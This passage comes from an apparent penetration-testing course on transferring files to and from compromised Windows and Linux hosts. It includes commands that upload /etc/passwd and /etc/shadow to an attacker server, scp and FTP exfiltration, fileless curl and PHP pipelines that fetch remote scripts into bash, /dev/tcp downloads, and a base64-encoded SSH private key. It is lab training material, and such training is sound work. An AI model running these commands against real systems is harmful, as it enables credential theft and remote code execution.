+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">C:\htb&gt; echo open 192.168.49.128 &gt; ftpcommand.txt
+C:\htb&gt; echo USER anonymous &gt;&gt; ftpcommand.txt
+C:\htb&gt; echo binary &gt;&gt; ftpcommand.txt
+C:\htb&gt; echo PUT c:\windows\system32\drivers\etc\hosts &gt;&gt; ftpcommand.txt
+C:\htb&gt; echo bye &gt;&gt; ftpcommand.txt
+C:\htb&gt; ftp -v -n -s:ftpcommand.txt
+<span class="hljs-meta prompt_">ftp&gt; </span><span class="language-bash">open 192.168.49.128</span>
+
+Log in with USER and PASS first.
+<span class="hljs-meta prompt_">
+
+ftp&gt; </span><span class="language-bash">USER anonymous</span>
+<span class="hljs-meta prompt_">ftp&gt; </span><span class="language-bash">PUT c:\windows\system32\drivers\etc\hosts</span>
+<span class="hljs-meta prompt_">ftp&gt; </span><span class="language-bash"><span class="hljs-built_in">bye</span></span>
+</code></pre></div><hr>
+<h2 id="section-2-h2-12" class="anchored">Recap</h2>
+<p>We discussed several methods for downloading and uploading files using Windows native tools, but there's more. In the following sections, we'll discuss other mechanisms and tools we can use to perform file transfer operations.</p>
+<h2 id="section-2-h2-13" class="anchored">Linux File Transfer Methods</h2>
+<hr>
+<p>Linux is a versatile operating system, which commonly has many different tools we can use to perform file transfers. Understanding file transfer methods in Linux can help attackers and defenders improve their skills to attack networks and prevent sophisticated attacks.</p>
+<p>A few years ago, we were contacted to perform incident response on some web servers. We found multiple threat actors in six out of the nine web servers we investigated. The threat actor found a SQL Injection vulnerability. They used a Bash script that, when executed, attempted to download another piece of malware that connected to the threat actor's command and control server.</p>
+<p>The Bash script they used tried three download methods to get the other piece of malware that connected to the command and control server. Its first attempt was to use <code>cURL</code>. If that failed, it attempted to use <code>wget</code>, and if that failed, it used <code>Python</code>. All three methods use <code>HTTP</code> to communicate.</p>
+<p>Although Linux can communicate via FTP, SMB like Windows, most malware on all different operating systems uses <code>HTTP</code> and <code>HTTPS</code> for communication.</p>
+<p>This section will review multiple ways to transfer files on Linux, including HTTP, Bash, SSH, etc.</p>
+<hr>
+<h2 id="section-2-h2-14" class="anchored">Download Operations</h2>
+<p>We have access to the machine <code>NIX04</code>, and we need to download a file from our <code>Pwnbox</code> machine. Let's see how we can accomplish this using multiple file download methods.</p>
+<p><img class="md-image" src="../../assets/media/3f/3f440fb7efcc9a05.webp" alt="Network diagram showing two Linux PCs, a Layer 2 switch, a firewall, and a cloud connection." width="595" height="162" loading="lazy" decoding="async" data-full="../../assets/media/3f/3f440fb7efcc9a05.webp" data-caption="Network diagram showing two Linux PCs, a Layer 2 switch, a firewall, and a cloud connection."></p>
+<h2 id="section-2-h2-15" class="anchored">Base64 Encoding / Decoding</h2>
+<p>Depending on the file size we want to transfer, we can use a method that does not require network communication. If we have access to a terminal, we can encode a file to a base64 string, copy its content into the terminal and perform the reverse operation. Let's see how we can do this with Bash.</p>
+<h4>Pwnbox - Check File MD5 hash</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">md5sum id_rsa
+
+4e301756a07ded0a2dd6953abf015278  id_rsa
+</code></pre></div><p>We use <code>cat</code> to print the file content, and base64 encode the output using a pipe <code>|</code>. We used the option <code>-w 0</code> to create only one line and ended up with the command with a semi-colon (;) and <code>echo</code> keyword to start a new line and make it easier to copy.</p>
+<h4>Pwnbox - Encode SSH Key to Base64</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">cat id_rsa |base64 -w 0;echo
+
+LS0tLS1CRUdJTiBPUEVOU1NIIFBSSVZBVEUgS0VZLS0tLS0KYjNCbGJuTnphQzFyWlhrdGRqRUFBQUFBQkc1dmJtVUFBQUFFYm05dVpRQUFBQUFBQUFBQkFBQUFsd0FBQUFkemMyZ3RjbgpOaEFBQUFBd0VBQVFBQUFJRUF6WjE0dzV1NU9laHR5SUJQSkg3Tm9Yai84YXNHRUcxcHpJbmtiN2hIMldRVGpMQWRYZE9kCno3YjJtd0tiSW56VmtTM1BUR3ZseGhDVkRRUmpBYzloQ3k1Q0duWnlLM3U2TjQ3RFhURFY0YUtkcXl0UTFUQXZZUHQwWm8KVWh2bEo5YUgxclgzVHUxM2FRWUNQTVdMc2JOV2tLWFJzSk11dTJONkJoRHVmQThhc0FBQUlRRGJXa3p3MjFwTThBQUFBSApjM05vTFhKellRQUFBSUVBeloxNHc1dTVPZWh0eUlCUEpIN05vWGovOGFzR0VHMXB6SW5rYjdoSDJXUVRqTEFkWGRPZHo3CmIybXdLYkluelZrUzNQVEd2bHhoQ1ZEUVJqQWM5aEN5NUNHblp5SzN1Nk40N0RYVERWNGFLZHF5dFExVEF2WVB0MFpvVWgKdmxKOWFIMXJYM1R1MTNhUVlDUE1XTHNiTldrS1hSc0pNdXUyTjZCaER1ZkE4YXNBQUFBREFRQUJBQUFBZ0NjQ28zRHBVSwpFdCtmWTZjY21JelZhL2NEL1hwTlRsRFZlaktkWVFib0ZPUFc5SjBxaUVoOEpyQWlxeXVlQTNNd1hTWFN3d3BHMkpvOTNPCllVSnNxQXB4NlBxbFF6K3hKNjZEdzl5RWF1RTA5OXpodEtpK0pvMkttVzJzVENkbm92Y3BiK3Q3S2lPcHlwYndFZ0dJWVkKZW9VT2hENVJyY2s5Q3J2TlFBem9BeEFBQUFRUUNGKzBtTXJraklXL09lc3lJRC9JQzJNRGNuNTI0S2NORUZ0NUk5b0ZJMApDcmdYNmNoSlNiVWJsVXFqVEx4NmIyblNmSlVWS3pUMXRCVk1tWEZ4Vit0K0FBQUFRUURzbGZwMnJzVTdtaVMyQnhXWjBNCjY2OEhxblp1SWc3WjVLUnFrK1hqWkdqbHVJMkxjalRKZEd4Z0VBanhuZEJqa0F0MExlOFphbUt5blV2aGU3ekkzL0FBQUEKUVFEZWZPSVFNZnQ0R1NtaERreWJtbG1IQXRkMUdYVitOQTRGNXQ0UExZYzZOYWRIc0JTWDJWN0liaFA1cS9yVm5tVHJRZApaUkVJTW84NzRMUkJrY0FqUlZBQUFBRkhCc1lXbHVkR1Y0ZEVCamVXSmxjbk53WVdObEFRSURCQVVHCi0tLS0tRU5EIE9QRU5TU0ggUFJJVkFURSBLRVktLS0tLQo=
+</code></pre></div><p>We copy this content, paste it onto our Linux target machine, and use <code>base64</code> with the option `-d' to decode it.</p>
+<h4>Linux - Decode the File</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">echo -n 'LS0tLS1CRUdJTiBPUEVOU1NIIFBSSVZBVEUgS0VZLS0tLS0KYjNCbGJuTnphQzFyWlhrdGRqRUFBQUFBQkc1dmJtVUFBQUFFYm05dVpRQUFBQUFBQUFBQkFBQUFsd0FBQUFkemMyZ3RjbgpOaEFBQUFBd0VBQVFBQUFJRUF6WjE0dzV1NU9laHR5SUJQSkg3Tm9Yai84YXNHRUcxcHpJbmtiN2hIMldRVGpMQWRYZE9kCno3YjJtd0tiSW56VmtTM1BUR3ZseGhDVkRRUmpBYzloQ3k1Q0duWnlLM3U2TjQ3RFhURFY0YUtkcXl0UTFUQXZZUHQwWm8KVWh2bEo5YUgxclgzVHUxM2FRWUNQTVdMc2JOV2tLWFJzSk11dTJONkJoRHVmQThhc0FBQUlRRGJXa3p3MjFwTThBQUFBSApjM05vTFhKellRQUFBSUVBeloxNHc1dTVPZWh0eUlCUEpIN05vWGovOGFzR0VHMXB6SW5rYjdoSDJXUVRqTEFkWGRPZHo3CmIybXdLYkluelZrUzNQVEd2bHhoQ1ZEUVJqQWM5aEN5NUNHblp5SzN1Nk40N0RYVERWNGFLZHF5dFExVEF2WVB0MFpvVWgKdmxKOWFIMXJYM1R1MTNhUVlDUE1XTHNiTldrS1hSc0pNdXUyTjZCaER1ZkE4YXNBQUFBREFRQUJBQUFBZ0NjQ28zRHBVSwpFdCtmWTZjY21JelZhL2NEL1hwTlRsRFZlaktkWVFib0ZPUFc5SjBxaUVoOEpyQWlxeXVlQTNNd1hTWFN3d3BHMkpvOTNPCllVSnNxQXB4NlBxbFF6K3hKNjZEdzl5RWF1RTA5OXpodEtpK0pvMkttVzJzVENkbm92Y3BiK3Q3S2lPcHlwYndFZ0dJWVkKZW9VT2hENVJyY2s5Q3J2TlFBem9BeEFBQUFRUUNGKzBtTXJraklXL09lc3lJRC9JQzJNRGNuNTI0S2NORUZ0NUk5b0ZJMApDcmdYNmNoSlNiVWJsVXFqVEx4NmIyblNmSlVWS3pUMXRCVk1tWEZ4Vit0K0FBQUFRUURzbGZwMnJzVTdtaVMyQnhXWjBNCjY2OEhxblp1SWc3WjVLUnFrK1hqWkdqbHVJMkxjalRKZEd4Z0VBanhuZEJqa0F0MExlOFphbUt5blV2aGU3ekkzL0FBQUEKUVFEZWZPSVFNZnQ0R1NtaERreWJtbG1IQXRkMUdYVitOQTRGNXQ0UExZYzZOYWRIc0JTWDJWN0liaFA1cS9yVm5tVHJRZApaUkVJTW84NzRMUkJrY0FqUlZBQUFBRkhCc1lXbHVkR1Y0ZEVCamVXSmxjbk53WVdObEFRSURCQVVHCi0tLS0tRU5EIE9QRU5TU0ggUFJJVkFURSBLRVktLS0tLQo=' | base64 -d &gt; id_rsa
+</code></pre></div><p>Finally, we can confirm if the file was transferred successfully using the <code>md5sum</code> command.</p>
+<h4>Linux - Confirm the MD5 Hashes Match</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">md5sum id_rsa
+
+4e301756a07ded0a2dd6953abf015278  id_rsa
+</code></pre></div><div class="card bg-light">
+     <div class="card-body">
+          <p class="mb-0"><b>Note:</b> You can also upload files using the reverse operation. From your compromised target cat and base64 encode a file and decode it in your Pwnbox.</p>
+     </div>
+</div>
+<h2 id="section-2-h2-16" class="anchored">Web Downloads with Wget and cURL</h2>
+<p>Two of the most common utilities in Linux distributions to interact with web applications are <code>wget</code> and <code>curl</code>. These tools are installed on many Linux distributions.</p>
+<p>To download a file using <code>wget</code>, we need to specify the URL and the option `-O' to set the output filename.</p>
+<h4>Download a File Using wget</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">wget https://raw.githubusercontent.com/rebootuser/LinEnum/master/LinEnum.sh -O /tmp/LinEnum.sh
+</code></pre></div><p><code>cURL</code> is very similar to <code>wget</code>, but the output filename option is lowercase `-o'.</p>
+<h4>Download a File Using cURL</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">curl -o /tmp/LinEnum.sh https://raw.githubusercontent.com/rebootuser/LinEnum/master/LinEnum.sh
+</code></pre></div><hr>
+<h2 id="section-2-h2-17" class="anchored">Fileless Attacks Using Linux</h2>
+<p>Because of the way Linux works and how <a href="https://www.geeksforgeeks.org/piping-in-unix-or-linux/" target="_blank" rel="noopener noreferrer">pipes operate</a>, most of the tools we use in Linux can be used to replicate fileless operations, which means that we don't have to download a file to execute it.</p>
+<div class="card bg-light">
+     <div class="card-body">
+          <p class="mb-0"><b>Note:</b> Some payloads such as <code>mkfifo</code> write files to disk. Keep in mind that while the execution of the payload may be fileless when you use a pipe, depending on the payload chosen it may create temporary files on the OS.</p>
+     </div>
+</div>
+<p>Let's take the <code>cURL</code> command we used, and instead of downloading LinEnum.sh, let's execute it directly using a pipe.</p>
+<h4>Fileless Download with cURL</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">curl https://raw.githubusercontent.com/rebootuser/LinEnum/master/LinEnum.sh | bash
+</code></pre></div><p>Similarly, we can download a Python script file from a web server and pipe it into the Python binary. Let's do that, this time using <code>wget</code>.</p>
+<h4>Fileless Download with wget</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">wget -qO- https://raw.githubusercontent.com/juliourena/plaintext/master/Scripts/helloworld.py | python3
+
+Hello World!
+</code></pre></div><hr>
+<h2 id="section-2-h2-18" class="anchored">Download with Bash (/dev/tcp)</h2>
+<p>There may also be situations where none of the well-known file transfer tools are available. As long as Bash version 2.04 or greater is installed (compiled with --enable-net-redirections), the built-in /dev/TCP device file can be used for simple file downloads.</p>
+<h4>Connect to the Target Webserver</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">exec 3&lt;&gt;/dev/tcp/10.10.10.32/80
+</code></pre></div><h4>HTTP GET Request</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">echo -e "GET /LinEnum.sh HTTP/1.1\n\n"&gt;&amp;3
+</code></pre></div><h4>Print the Response</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">cat &lt;&amp;3
+</code></pre></div><hr>
+<h2 id="section-2-h2-19" class="anchored">SSH Downloads</h2>
+<p>SSH (or Secure Shell) is a protocol that allows secure access to remote computers. SSH implementation comes with an <code>SCP</code> utility for remote file transfer that, by default, uses the SSH protocol.</p>
+<p><code>SCP</code> (secure copy) is a command-line utility that allows you to copy files and directories between two hosts securely. We can copy our files from local to remote servers and from remote servers to our local machine.</p>
+<p><code>SCP</code> is very similar to <code>copy</code> or <code>cp</code>, but instead of providing a local path, we need to specify a username, the remote IP address or DNS name, and the user's credentials.</p>
+<p>Before we begin downloading files from our target Linux machine to our Pwnbox, let's set up an SSH server in our Pwnbox.</p>
+<h4>Enabling the SSH Server</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo systemctl enable ssh
+
+Synchronizing state of ssh.service with SysV service script with /lib/systemd/systemd-sysv-install.
+Executing: /lib/systemd/systemd-sysv-install enable ssh
+Use of uninitialized value $service in hash element at /usr/sbin/update-rc.d line 26, &lt;DATA&gt; line 45
+...SNIP...
+</code></pre></div><h4>Starting the SSH Server</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo systemctl start ssh
+</code></pre></div><h4>Checking for SSH Listening Port</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">netstat -lnpt
+
+(Not all processes could be identified, non-owned process info
+ will not be shown, you would have to be root to see it all.)
+Active Internet connections (only servers)
+Proto Recv-Q Send-Q Local Address           Foreign Address         State       PID/Program name    
+tcp        0      0 0.0.0.0:22              0.0.0.0:*               LISTEN      - 
+</code></pre></div><p>Now we can begin transferring files. We need to specify the IP address of our Pwnbox and the username and password.</p>
+<h4>Linux - Downloading Files Using SCP</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">scp plaintext@192.168.49.128:/root/myroot.txt . 
+</code></pre></div><div class="card bg-light">
+     <div class="card-body">
+          <p class="mb-0"><b>Note:</b> You can create a temporary user account for file transfers and avoid using your primary credentials or keys on a remote computer. </p>
+     </div>
+</div>
+<hr>
+<h2 id="section-2-h2-20" class="anchored">Upload Operations</h2>
+<p>There are also situations such as binary exploitation and packet capture analysis, where we must upload files from our target machine onto our attack host. The methods we used for downloads will also work for uploads. Let's see how we can upload files in various ways.</p>
+<hr>
+<h2 id="section-2-h2-21" class="anchored">Web Upload</h2>
+<p>As mentioned in the <code>Windows File Transfer Methods</code> section, we can use <a href="https://github.com/Densaugeo/uploadserver" target="_blank" rel="noopener noreferrer">uploadserver</a>, an extended module of the Python <code>HTTP.Server</code> module, which includes a file upload page. For this Linux example, let's see how we can configure the <code>uploadserver</code> module to use <code>HTTPS</code> for secure communication.</p>
+<p>The first thing we need to do is to install the<code> uploadserver</code> module.</p>
+<h4>Pwnbox - Start Web Server</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo python3 -m pip install --user uploadserver
+
+Collecting uploadserver
+  Using cached uploadserver-2.0.1-py3-none-any.whl (6.9 kB)
+Installing collected packages: uploadserver
+Successfully installed uploadserver-2.0.1
+</code></pre></div><p>Now we need to create a certificate. In this example, we are using a self-signed certificate.</p>
+<h4>Pwnbox - Create a Self-Signed Certificate</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">openssl req -x509 -out server.pem -keyout server.pem -newkey rsa:2048 -nodes -sha256 -subj '/CN=server'
+
+Generating a RSA private key
+................................................................................+++++
+.......+++++
+writing new private key to 'server.pem'
+-----
+</code></pre></div><p>The webserver should not host the certificate. We recommend creating a new directory to host the file for our webserver.</p>
+<h4>Pwnbox - Start Web Server</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">mkdir https &amp;&amp; cd https
+</code></pre></div><div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo python3 -m uploadserver 443 --server-certificate ~/server.pem
+
+File upload available at /upload
+Serving HTTPS on 0.0.0.0 port 443 (https://0.0.0.0:443/) ...
+</code></pre></div><p>Now from our compromised machine, let's upload the <code>/etc/passwd</code> and <code>/etc/shadow</code> files.</p>
+<h4>Linux - Upload Multiple Files</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">curl -X POST https://192.168.49.128/upload -F 'files=@/etc/passwd' -F 'files=@/etc/shadow' --insecure
+</code></pre></div><p>We used the option <code>--insecure</code> because we used a self-signed certificate that we trust.</p>
+<hr>
+<h2 id="section-2-h2-22" class="anchored">Alternative Web File Transfer Method</h2>
+<p>Since Linux distributions usually have <code>Python</code> or <code>php</code> installed, starting a web server to transfer files is straightforward. Also, if the server we compromised is a web server, we can move the files we want to transfer to the web server directory and access them from the web page, which means that we are downloading the file from our Pwnbox.</p>
+<p>It is possible to stand up a web server using various languages. A compromised Linux machine may not have a web server installed. In such cases, we can use a mini web server. What they perhaps lack in security, they make up for flexibility, as the webroot location and listening ports can quickly be changed.</p>
+<h4>Linux -  Creating a Web Server with Python3</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python3 -m http.server
+
+Serving HTTP on 0.0.0.0 port 8000 (http://0.0.0.0:8000/) ...
+</code></pre></div><h4>Linux -  Creating a Web Server with Python2.7</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python2.7 -m SimpleHTTPServer
+
+Serving HTTP on 0.0.0.0 port 8000 (http://0.0.0.0:8000/) ...
+</code></pre></div><h4>Linux -  Creating a Web Server with PHP</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">php -S 0.0.0.0:8000
+
+[Fri May 20 08:16:47 2022] PHP 7.4.28 Development Server (http://0.0.0.0:8000) started
+</code></pre></div><h4>Linux -  Creating a Web Server with Ruby</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">ruby -run -ehttpd . -p8000
+
+[2022-05-23 09:35:46] INFO  WEBrick 1.6.1
+[2022-05-23 09:35:46] INFO  ruby 2.7.4 (2021-07-07) [x86_64-linux-gnu]
+[2022-05-23 09:35:46] INFO  WEBrick::HTTPServer#start: pid=1705 port=8000
+</code></pre></div><h4>Download the File from the Target Machine onto the Pwnbox</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">wget 192.168.49.128:8000/filetotransfer.txt
+
+--2022-05-20 08:13:05--  http://192.168.49.128:8000/filetotransfer.txt
+Connecting to 192.168.49.128:8000... connected.
+HTTP request sent, awaiting response... 200 OK
+Length: 0 [text/plain]
+Saving to: 'filetotransfer.txt'
+
+filetotransfer.txt                       [ &lt;=&gt;                                                                  ]       0  --.-KB/s    in 0s      
+
+2022-05-20 08:13:05 (0.00 B/s) - ‘filetotransfer.txt’ saved [0/0]
+</code></pre></div><div class="card bg-light">
+     <div class="card-body">
+          <p class="mb-0"><b>Note:</b> When we start a new web server using Python or PHP, it's important to consider that inbound traffic may be blocked. We are transferring a file from our target onto our attack host, but we are not uploading the file.</p>
+     </div>
+</div>
+<hr>
+<h2 id="section-2-h2-23" class="anchored">SCP Upload</h2>
+<p>We may find some companies that allow the <code>SSH protocol</code> (TCP/22)  for outbound connections, and if that's the case, we can use an SSH server with the <code>scp</code> utility to upload files. Let's attempt to upload a file to the target machine using the SSH protocol.</p>
+<h4>File Upload using SCP</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">scp /etc/passwd htb-student@10.129.86.90:/home/htb-student/
+
+htb-student@10.129.86.90's password: 
+passwd                                                                                                           100% 3414     6.7MB/s   00:00
+</code></pre></div><div class="card bg-light">
+     <div class="card-body">
+          <p class="mb-0"><b>Note:</b> Remember that scp syntax is similar to cp or copy.</p>
+     </div>
+</div>
+<hr>
+<h2 id="section-2-h2-24" class="anchored">Onwards</h2>
+<p>These are the most common file transfer methods using built-in tools on Linux systems, but there's more. In the following sections, we'll discuss other mechanisms and tools we can use to perform file transfer operations.</p>
+</div></section>
+<section class="lesson" id="section-3" data-section="3"><div class="lesson-kicker">Bagian 03</div><h1>Transferring Files with Code<a class="anchor" href="#section-3" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>It's common to find different programming languages installed on the machines we are targeting. Programming languages such as Python, PHP, Perl, and Ruby are commonly available in Linux distributions but can also be installed on Windows, although this is far less common.</p>
+<p>We can use some Windows default applications, such as <code>cscript</code> and <code>mshta</code>, to execute JavaScript or VBScript code. JavaScript can also run on Linux hosts.</p>
+<p>According to Wikipedia, there are around <a href="https://en.wikipedia.org/wiki/List_of_programming_languages" target="_blank" rel="noopener noreferrer">700 programming languages</a>, and we can create code in any programing language, to download, upload or execute instructions to the OS. This section will provide a few examples using common programming languages.</p>
+<hr>
+<h2 id="section-3-h2-1" class="anchored">Python</h2>
+<p>Python is a popular programming language. Currently, version 3 is supported, but we may find servers where Python version 2.7 still exists. <code>Python</code> can run one-liners from an operating system command line using the option <code>-c</code>. Let's see some examples:</p>
+<h4>Python 2 - Download</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python2.7 -c 'import urllib;urllib.urlretrieve("https://raw.githubusercontent.com/rebootuser/LinEnum/master/LinEnum.sh", "LinEnum.sh")'
+</code></pre></div><h4>Python 3 - Download</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python3 -c 'import urllib.request;urllib.request.urlretrieve("https://raw.githubusercontent.com/rebootuser/LinEnum/master/LinEnum.sh", "LinEnum.sh")'
+</code></pre></div><hr>
+<h2 id="section-3-h2-2" class="anchored">PHP</h2>
+<p><code>PHP</code> is also very prevalent and provides multiple file transfer methods. <a href="https://w3techs.com/technologies/details/pl-php" target="_blank" rel="noopener noreferrer">According to W3Techs' data</a>, PHP is used by 77.4% of all websites with a known server-side programming language. Although the information is not precise, and the number may be slightly lower, we will often encounter web services that use PHP when performing an offensive operation.</p>
+<p>Let's see some examples of downloading files using PHP.</p>
+<p>In the following example, we will use the PHP <a href="https://www.php.net/manual/en/function.file-get-contents.php" target="_blank" rel="noopener noreferrer">file_get_contents() module</a> to download content from a website combined with the <a href="https://www.php.net/manual/en/function.file-put-contents.php" target="_blank" rel="noopener noreferrer">file_put_contents() module</a> to save the file into a directory. <code>PHP</code> can be used to run one-liners from an operating system command line using the option <code>-r</code>.</p>
+<h4>PHP Download with File_get_contents()</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">php -r '$file = file_get_contents("https://raw.githubusercontent.com/rebootuser/LinEnum/master/LinEnum.sh"); file_put_contents("LinEnum.sh",$file);'
+</code></pre></div><p>An alternative to <code>file_get_contents()</code> and <code>file_put_contents()</code> is the <a href="https://www.php.net/manual/en/function.fopen.php" target="_blank" rel="noopener noreferrer">fopen()  module</a>. We can use this module to open a URL, read it's content and save it into a file.</p>
+<h4>PHP Download with Fopen()</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">php -r 'const BUFFER = 1024; $fremote = 
+fopen("https://raw.githubusercontent.com/rebootuser/LinEnum/master/LinEnum.sh", "rb"); $flocal = fopen("LinEnum.sh", "wb"); while ($buffer = fread($fremote, BUFFER)) { fwrite($flocal, $buffer); } fclose($flocal); fclose($fremote);'
+</code></pre></div><hr>
+<p>We can also send the downloaded content to a pipe instead, similar to the fileless example we executed in the previous section using cURL and wget.</p>
+<h4>PHP Download a File and Pipe it to Bash</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">php -r '$lines = @file("https://raw.githubusercontent.com/rebootuser/LinEnum/master/LinEnum.sh"); foreach ($lines as $line_num =&gt; $line) { echo $line; }' | bash
+</code></pre></div><div class="card bg-light">
+     <div class="card-body">
+          <p class="mb-0"><b>Note:</b> The URL can be used as a filename with the @file function if the fopen wrappers have been enabled. </p>
+     </div>
+</div>
+<hr>
+<h2 id="section-3-h2-3" class="anchored">Other Languages</h2>
+<p><code>Ruby</code> and <code>Perl</code> are other popular languages that can also be used to transfer files. These two programming languages also support running one-liners from an operating system command line using the option <code>-e</code>.</p>
+<hr>
+<h4>Ruby - Download a File</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">ruby -e 'require "net/http"; File.write("LinEnum.sh", Net::HTTP.get(URI.parse("https://raw.githubusercontent.com/rebootuser/LinEnum/master/LinEnum.sh")))'
+</code></pre></div><hr>
+<h4>Perl - Download a File</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">perl -e 'use LWP::Simple; getstore("https://raw.githubusercontent.com/rebootuser/LinEnum/master/LinEnum.sh", "LinEnum.sh");'
+</code></pre></div><hr>
+<h2 id="section-3-h2-4" class="anchored">JavaScript</h2>
+<p>JavaScript is a scripting or programming language that allows you to implement complex features on web pages. Like with other programming languages, we can use it for many different things.</p>
+<p>The following JavaScript code is based on <a href="https://superuser.com/questions/25538/how-to-download-files-from-command-line-in-windows-like-wget-or-curl/373068" target="_blank" rel="noopener noreferrer">this</a> post, and we can download a file using it. We'll create a file called <code>wget.js</code> and save the following content:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript"><span class="hljs-keyword">var</span> <span class="hljs-title class_">WinHttpReq</span> = <span class="hljs-keyword">new</span> <span class="hljs-title class_">ActiveXObject</span>(<span class="hljs-string">"WinHttp.WinHttpRequest.5.1"</span>);
+<span class="hljs-title class_">WinHttpReq</span>.<span class="hljs-title class_">Open</span>(<span class="hljs-string">"GET"</span>, <span class="hljs-title class_">WScript</span>.<span class="hljs-title class_">Arguments</span>(<span class="hljs-number">0</span>), <span class="hljs-comment">/*async=*/</span><span class="hljs-literal">false</span>);
+<span class="hljs-title class_">WinHttpReq</span>.<span class="hljs-title class_">Send</span>();
+<span class="hljs-title class_">BinStream</span> = <span class="hljs-keyword">new</span> <span class="hljs-title class_">ActiveXObject</span>(<span class="hljs-string">"ADODB.Stream"</span>);
+<span class="hljs-title class_">BinStream</span>.<span class="hljs-property">Type</span> = <span class="hljs-number">1</span>;
+<span class="hljs-title class_">BinStream</span>.<span class="hljs-title class_">Open</span>();
+<span class="hljs-title class_">BinStream</span>.<span class="hljs-title class_">Write</span>(<span class="hljs-title class_">WinHttpReq</span>.<span class="hljs-property">ResponseBody</span>);
